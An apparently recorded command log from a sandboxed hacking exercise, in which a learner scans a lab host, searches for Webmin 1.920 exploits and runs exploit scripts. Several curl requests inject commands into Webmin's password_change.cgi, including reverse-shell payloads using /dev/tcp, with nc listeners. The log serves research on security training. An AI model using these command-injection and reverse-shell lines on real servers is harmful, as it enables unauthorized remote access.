@@ -1,0 +1,812 @@
+{
+ "session_id": "svabensky-Locust_3302_2022-04-28_sandbox-66-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1651130246.179,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "whoami",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "id",
+   "t_start": 0.8240001201629639,
+   "t_enter": 0.8240001201629639,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "ifconfig",
+   "t_start": 16.593000173568726,
+   "t_enter": 16.593000173568726,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "sudo nmap -sn 172.18.1.15",
+   "t_start": 39.8289999961853,
+   "t_enter": 39.8289999961853,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "sudo nmap -sn 172.18.1.5",
+   "t_start": 42.58200001716614,
+   "t_enter": 42.58200001716614,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "sudo nmap -sn 172.18.1.5/24",
+   "t_start": 53.70300006866455,
+   "t_enter": 53.70300006866455,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "sudo nmap -sC -sV 172.18.1.5",
+   "t_start": 101.72500014305115,
+   "t_enter": 101.72500014305115,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "sudo nmap -sC -sV -p- 172.18.1.5",
+   "t_start": 203.94900012016296,
+   "t_enter": 203.94900012016296,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "searchsploit Miniserv 1.920",
+   "t_start": 405.0240001678467,
+   "t_enter": 405.0240001678467,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "searchsploit Miniserv",
+   "t_start": 408.93300008773804,
+   "t_enter": 408.93300008773804,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "searchsploit webmin",
+   "t_start": 420.0570001602173,
+   "t_enter": 420.0570001602173,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "searchsploit webmin 1.920",
+   "t_start": 449.1050000190735,
+   "t_enter": 449.1050000190735,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "cd Desktop",
+   "t_start": 453.9010000228882,
+   "t_enter": 453.9010000228882,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "searchsploit -x linux/webapps/47293.sh",
+   "t_start": 462.09800004959106,
+   "t_enter": 462.09800004959106,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "searchsploit -m linux/webapps/47293.sh",
+   "t_start": 509.4260001182556,
+   "t_enter": 509.4260001182556,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "ls -lA",
+   "t_start": 511.78700017929077,
+   "t_enter": 511.78700017929077,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "nano 47293.sh",
+   "t_start": 517.2200000286102,
+   "t_enter": 517.2200000286102,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "bash 47293.sh",
+   "t_start": 547.3440001010895,
+   "t_enter": 547.3440001010895,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "sh 47293.sh",
+   "t_start": 553.3310000896454,
+   "t_enter": 553.3310000896454,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "nano 47293.sh",
+   "t_start": 557.0820000171661,
+   "t_enter": 557.0820000171661,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "sh 47293.sh https://172.18.1.5:10000",
+   "t_start": 597.6270000934601,
+   "t_enter": 597.6270000934601,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "nano 47293.sh",
+   "t_start": 606.1119999885559,
+   "t_enter": 606.1119999885559,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "cd Desktop",
+   "t_start": 691.5730001926422,
+   "t_enter": 691.5730001926422,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "nano 47293.sh",
+   "t_start": 694.710000038147,
+   "t_enter": 694.710000038147,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "nano 47293.sh",
+   "t_start": 834.576000213623,
+   "t_enter": 834.576000213623,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "curl -ks 172.18.1.5:1000",
+   "t_start": 859.2760000228882,
+   "t_enter": 859.2760000228882,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "sudo nmap -sC -sV 172.18.1.5",
+   "t_start": 880.4280002117157,
+   "t_enter": 880.4280002117157,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "curl -ks curl -ks jttp://172.18.1.5:10000",
+   "t_start": 947.6650002002716,
+   "t_enter": 947.6650002002716,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "curl -ks curl -ks http://172.18.1.5:10000",
+   "t_start": 950.170000076294,
+   "t_enter": 950.170000076294,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "curl -ks curl -ks https://172.18.1.5:10000",
+   "t_start": 955.654000043869,
+   "t_enter": 955.654000043869,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "curl -ks curl -ks http://172.18.1.5:10000",
+   "t_start": 963.2810001373291,
+   "t_enter": 963.2810001373291,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "curl -ks http://172.18.1.5:10000",
+   "t_start": 969.5940001010895,
+   "t_enter": 969.5940001010895,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "cat 47293.sh",
+   "t_start": 977.7320001125336,
+   "t_enter": 977.7320001125336,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "bash 47293.sh http://172.18.1.5:10000",
+   "t_start": 1028.7850000858307,
+   "t_enter": 1028.7850000858307,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "searchsploit webmin 1.920",
+   "t_start": 1060.1170001029968,
+   "t_enter": 1060.1170001029968,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "searchsploit -m linux/remote/47230.rb",
+   "t_start": 1079.781000137329,
+   "t_enter": 1079.781000137329,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "nano 47230.rb",
+   "t_start": 1087.1360001564026,
+   "t_enter": 1087.1360001564026,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "ruby 47230.rb",
+   "t_start": 1099.0640001296997,
+   "t_enter": 1099.0640001296997,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "ruby 47230.rb --help",
+   "t_start": 1117.4010000228882,
+   "t_enter": 1117.4010000228882,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "cat 47293.sh",
+   "t_start": 1125.5780000686646,
+   "t_enter": 1125.5780000686646,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "curl -ks 'http://172.18.1.5:1000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=id|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:1000/session_login.cgi'|grep $FLAG>/dev/null 2>&1",
+   "t_start": 1252.2699999809265,
+   "t_enter": 1252.2699999809265,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "curl -ks 'http://172.18.1.5:1000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=id|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:1000/session_login.cgi'|grep f3a0c13c3765137bcde68572707ae5c0 >/dev/null 2>&1",
+   "t_start": 1280.1550002098083,
+   "t_enter": 1280.1550002098083,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "curl -ks 'http://172.18.1.5:1000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=id|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:1000/session_login.cgi'|grep f3a0c13c3765137bcde68572707ae5c0 >/dev/null 2>&1",
+   "t_start": 1315.8849999904633,
+   "t_enter": 1315.8849999904633,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": "curl -ks 'http://172.18.1.5:1000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=id|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:1000/session_login.cgi'|grep f3a0c13c3765137bcde68572707ae5c0",
+   "t_start": 1378.00200009346,
+   "t_enter": 1378.00200009346,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "curl -ks 'http://172.18.1.5:1000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=id|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:1000/session_login.cgi' | grep 'f3a0c13c3765137bcde68572707ae5c0'",
+   "t_start": 1443.4639999866486,
+   "t_enter": 1443.4639999866486,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 45,
+   "text": "curl -ks 'http://172.18.1.5:1000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=id|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:1000/session_login.cgi'",
+   "t_start": 1454.3070001602173,
+   "t_enter": 1454.3070001602173,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 46,
+   "text": "nano test",
+   "t_start": 1517.8720002174377,
+   "t_enter": 1517.8720002174377,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 47,
+   "text": "ping 8.8.8.8",
+   "t_start": 1555.1760001182556,
+   "t_enter": 1555.1760001182556,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 48,
+   "text": "ls -lA",
+   "t_start": 1648.1310000419617,
+   "t_enter": 1648.1310000419617,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 49,
+   "text": "python3 CVE_2019_15107.py",
+   "t_start": 1654.75,
+   "t_enter": 1654.75,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 50,
+   "text": "python CVE_2019_15107.py",
+   "t_start": 1663.4390001296997,
+   "t_enter": 1663.4390001296997,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 51,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:1000",
+   "t_start": 1677.8630001544952,
+   "t_enter": 1677.8630001544952,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 52,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:1000 id",
+   "t_start": 1681.183000087738,
+   "t_enter": 1681.183000087738,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 53,
+   "text": "nano CVE_2019_15107.py",
+   "t_start": 1700.1090002059937,
+   "t_enter": 1700.1090002059937,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 54,
+   "text": "nano CVE_2019_15107.py",
+   "t_start": 1745.848000049591,
+   "t_enter": 1745.848000049591,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 55,
+   "text": "nano CVE_2019_15107.py",
+   "t_start": 1771.6480000019073,
+   "t_enter": 1771.6480000019073,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 56,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:1000 cmd",
+   "t_start": 1793.0390000343323,
+   "t_enter": 1793.0390000343323,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 57,
+   "text": "cat webmin_rce.py",
+   "t_start": 2040.819000005722,
+   "t_enter": 2040.819000005722,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 58,
+   "text": "nc -lnvp 8888",
+   "t_start": 2070.4880001544952,
+   "t_enter": 2070.4880001544952,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 59,
+   "text": "python3 webmin_rce.py -t http://172.18.1.5:10000 -l 172.18.1.1 -p 8888",
+   "t_start": 2130.3550000190735,
+   "t_enter": 2130.3550000190735,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 60,
+   "text": "curl -ks 'http://172.18.1.5:10000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=id|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:10000/session_login.cgi'",
+   "t_start": 2153.419000148773,
+   "t_enter": 2153.419000148773,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 61,
+   "text": "curl -ks 'http://172.18.1.5:10000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=id|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:10000/session_login.cgi' | grep f3a0c13c3765137bcde68572707ae5c0",
+   "t_start": 2174.8250000476837,
+   "t_enter": 2174.8250000476837,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 62,
+   "text": "curl -ks 'http://172.18.1.5:10000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=whoami|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:10000/session_login.cgi' | grep f3a0c13c3765137bcde68572707ae5c0",
+   "t_start": 2192.401000022888,
+   "t_enter": 2192.401000022888,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 63,
+   "text": "cat 47293.sh",
+   "t_start": 2202.698000192642,
+   "t_enter": 2202.698000192642,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 64,
+   "text": "curl -ks 'http://172.18.1.5:10000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=whoami|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:10000/session_login.cgi' | grep f3a0c13c3765137bcde68572707ae5c0 >/dev/null 2>&1",
+   "t_start": 2213.3440001010895,
+   "t_enter": 2213.3440001010895,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 65,
+   "text": "curl -ks 'http://172.18.1.5:10000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=whoami|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:10000/session_login.cgi'",
+   "t_start": 2227.3830001354218,
+   "t_enter": 2227.3830001354218,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 66,
+   "text": "curl -ks 'http://172.18.1.5:10000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=id|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:10000/session_login.cgi'",
+   "t_start": 2292.6210000514984,
+   "t_enter": 2292.6210000514984,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 67,
+   "text": "ifconfig",
+   "t_start": 2441.3760001659393,
+   "t_enter": 2441.3760001659393,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 68,
+   "text": "nc -lnvp 8888",
+   "t_start": 2471.8389999866486,
+   "t_enter": 2471.8389999866486,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 69,
+   "text": "curl -ks 'http://172.18.1.5:10000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=bash -i >& /dev/tcp/192.168.131.119/8888 0>&1|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:10000/session_login.cgi'",
+   "t_start": 2474.878000020981,
+   "t_enter": 2474.878000020981,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 70,
+   "text": "curl -ks 'http://172.18.1.5:10000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=bash -i >& /dev/tcp/10.1.135.83/8888 0>&1|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:10000/session_login.cgi'",
+   "t_start": 2508.8300001621246,
+   "t_enter": 2508.8300001621246,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 71,
+   "text": "curl -ks 'http://172.18.1.5:10000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=bash -i >& /dev/tcp/172.18.1.5/8888 0>&1|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:10000/session_login.cgi'",
+   "t_start": 2559.5190000534058,
+   "t_enter": 2559.5190000534058,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 72,
+   "text": "curl -ks 'http://172.18.1.5:10000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=bash -i >& /dev/tcp/172.18.1.1/8888 0>&1|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:10000/session_login.cgi'",
+   "t_start": 2576.103000164032,
+   "t_enter": 2576.103000164032,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 73,
+   "text": "sudo nmap -sC -sV -p- 172.18.1.5",
+   "t_start": 2605.9450001716614,
+   "t_enter": 2605.9450001716614,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 74,
+   "text": "sudo nmap 172.18.1.5/24",
+   "t_start": 2612.111000061035,
+   "t_enter": 2612.111000061035,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 75,
+   "text": "curl -ks 'http://172.18.1.5:10000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=bash -i >& /dev/tcp/10.1.135.83/8888 0>&1|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:10000/session_login.cgi'",
+   "t_start": 2658.699000120163,
+   "t_enter": 2658.699000120163,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 76,
+   "text": "nc -lnvp 8888",
+   "t_start": 2683.1660001277924,
+   "t_enter": 2683.1660001277924,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 77,
+   "text": "curl -ks 'http://172.18.1.5:10000/password_change.cgi' -d 'user=wheel&pam=&expired=2&old=bash -i >& /dev/tcp/10.1.135.83/8888 0>&1|echo f3a0c13c3765137bcde68572707ae5c0&new1=wheel&new2=wheel' -H 'Cookie: redirect=1; testing=1; sid=x; sessiontest=1;' -H \"Content-Type: application/x-www-form-urlencoded\" -H 'Referer: http://172.18.1.5:10000/session_login.cgi'",
+   "t_start": 2689.322000026703,
+   "t_enter": 2689.322000026703,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 78,
+   "text": "ruby 47230.rb",
+   "t_start": 2733.6130001544952,
+   "t_enter": 2733.6130001544952,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 79,
+   "text": "ruby 47230.rb http://172.18.1.5:10000",
+   "t_start": 2794.603000164032,
+   "t_enter": 2794.603000164032,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 80,
+   "text": "ruby 47230.rb http://172.18.1.5:10000 cmd",
+   "t_start": 2797.9100000858307,
+   "t_enter": 2797.9100000858307,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 81,
+   "text": "msfconsole",
+   "t_start": 2977.190999984741,
+   "t_enter": 2977.190999984741,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 82,
+   "text": "ifconfig",
+   "t_start": 3047.1470000743866,
+   "t_enter": 3047.1470000743866,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 83,
+   "text": "cls",
+   "t_start": 3137.5460000038147,
+   "t_enter": 3137.5460000038147,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 84,
+   "text": "clear",
+   "t_start": 3140.6930000782013,
+   "t_enter": 3140.6930000782013,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 85,
+   "text": "ls -lA",
+   "t_start": 3181.9130001068115,
+   "t_enter": 3181.9130001068115,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 86,
+   "text": "ls -lA ../",
+   "t_start": 3202.6019999980927,
+   "t_enter": 3202.6019999980927,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 87,
+   "text": "ls -lA ../../",
+   "t_start": 3209.901000022888,
+   "t_enter": 3209.901000022888,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 88,
+   "text": "ls -lA ../../../",
+   "t_start": 3219.310000181198,
+   "t_enter": 3219.310000181198,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
